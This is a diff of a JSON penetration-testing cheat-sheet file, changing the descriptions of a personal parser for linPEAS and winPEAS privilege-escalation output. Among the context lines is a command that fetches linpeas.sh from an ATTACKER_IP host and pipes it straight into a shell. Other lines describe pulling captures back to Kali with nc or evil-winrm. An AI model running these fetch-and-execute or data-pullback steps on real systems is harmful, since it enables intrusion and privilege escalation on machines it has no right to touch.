@@ -12863,7 +12863,7 @@
    },
    {
     "cmd": "peasread linpeas-output.txt && xdg-open linpeas-output.html",
-    "explanation": "[KALI, in ~/evil] CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. Writes the clean text, JSON and HTML report beside the capture"
+    "explanation": "[KALI, in ~/evil] START HERE lists the quick wins, THEN CHECK THESE the leads that need one check, each with the commands to paste; kernel CVEs last. The HTML report opens with copy buttons and a tick box per lead"
    },
    {
     "cmd": "curl -s http://ATTACKER_IP:8081/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
@@ -12885,7 +12885,7 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py.",
   "workflow": true
  },
  {
@@ -12899,8 +12899,8 @@
   "objective": "Turn a linPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
-    "cmd": "peasread linpeas-output.txt",
-    "explanation": "[KALI, in ~/evil] Read it with peasread 2.0 first: CHECK THESE FIRST lists readable keys, dropped files, users who can reach root, sudo and SUID hits, each with the next command; kernel CVEs come last as the last resort. The greps below are the on-target fallback when the file never made it back"
+    "cmd": "peasread linpeas-output.txt && xdg-open linpeas-output.html",
+    "explanation": "[KALI, in ~/evil] START HERE lists the quick wins, THEN CHECK THESE the leads that need one check, each with the commands to paste; kernel CVEs last. The HTML report opens with copy buttons and a tick box per lead. The greps below are the on-target fallback when the file never made it back"
    },
    {
     "cmd": "grep -nE '95%|99%' /tmp/linpeas-output.txt | head -40",
@@ -12917,8 +12917,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "peasread linpeas-output.txt --top 50 && xdg-open linpeas-output.html",
-    "explanation": "The same read plus the fifty strongest red lines, and the offline HTML report in the browser",
+    "cmd": "peasread linpeas-output.txt --top 30",
+    "explanation": "The same read plus the first thirty raw [RED] lines in source order - mostly noise, a last skim when the leads are used up",
     "env": "kali"
    },
    {
@@ -13076,7 +13076,7 @@
   ],
   "tools": [],
   "links": [],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v3-sa-29",
@@ -17198,6 +17198,12 @@
     "route": "RDP"
    },
    {
+    "cmd": "peasread wp.txt; xdg-open wp.html",
+    "explanation": "[KALI, in ~/evil] START HERE lists the quick wins, THEN CHECK THESE the leads that need one check, each with the commands to paste; CVE version matches last. The HTML report opens with copy buttons and a tick box per lead",
+    "section": "READ",
+    "env": "kali"
+   },
+   {
     "cmd": "",
     "step": true,
     "explanation": "Read the capture with peasread and route each finding to its card",
@@ -17389,7 +17395,7 @@
     "why": "When winPEAS turns up nothing, try these"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py.",
   "workflow": true,
   "pickerLabel": "I am on the box via",
   "pickerAll": "show all",
